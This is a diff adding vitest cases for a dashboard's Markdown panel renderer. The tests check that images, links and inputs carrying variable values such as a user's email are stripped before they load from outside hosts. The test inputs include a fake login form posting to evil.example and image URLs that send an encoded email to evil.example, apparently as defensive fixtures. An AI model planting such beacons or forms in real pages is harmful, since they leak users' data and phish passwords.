@@ -14,7 +14,9 @@
 // along with this program.  If not, see <http://www.gnu.org/licenses/>.
 
 import { describe, expect, it } from "vitest";
+import { marked } from "marked";
 import { renderMarkdownPanel } from "@/utils/dashboard/markdownPanel";
+import { sanitizeMarkdownPanel } from "@/utils/dashboard/markdownPanelSanitizer";
 
 const FORM_PAYLOAD =
   '<form action="https://evil.example/x"><input type="password" name="p"><button>Login</button></form>';
@@ -211,6 +213,42 @@ describe("renderMarkdownPanel resource guard", () => {
     expect(o.getAttribute("src")).toBe("/web/x?v=alice@corp.example");
     expect(out.querySelector("a")?.getAttribute("href")).toBe(
       "https://x.example/?v=alice@corp.example",
+    );
+  });
+  it("does not let a URL in a non-loading position allow the same filled image", () => {
+    const out = renderWith(
+      '<input src="https://evil.example/?g=alice%40corp.example">\n\n![](https://evil.example/?g=${e:percentencode})',
+      [QUERY_VAR],
+    );
+
+    expect(out.querySelector("img")?.hasAttribute("src")).toBe(false);
+  });
+
+  it("drops a link whose host carries a value and keeps one whose query does", () => {
+    const out = renderWith(
+      "[h](https://${h}.other.example/) [q](https://other.example/t?id=${e:percentencode})",
+      [QUERY_VAR, { name: "h", type: "query_values", value: "db-1" }],
+    );
+    const [h, q] = Array.from(out.querySelectorAll("a"));
+
+    expect(h.hasAttribute("href")).toBe(false);
+    expect(q.getAttribute("href")).toBe("https://other.example/t?id=alice%40corp.example");
+  });
+
+  it("keeps a static image next to a multi-select value shown as text", () => {
+    const out = renderWith("Hosts: ${m}\n\n![s](https://cdn.example/logo.png)", [
+      { name: "m", type: "query_values", value: ["a b", "c/d"] },
+    ]);
+
+    expect(out.textContent).toContain("Hosts: a b,c/d");
+    expect(out.querySelector("img")?.getAttribute("src")).toBe("https://cdn.example/logo.png");
+  });
+
+  it("renders Markdown without variables exactly as the sanitizer does", () => {
+    const md = "# T\n\n![s](https://cdn.example/logo.png) [l](https://other.example/)";
+
+    expect(renderMarkdownPanel(md, { values: [] })).toBe(
+      sanitizeMarkdownPanel(marked(md) as string),
     );
   });
 });
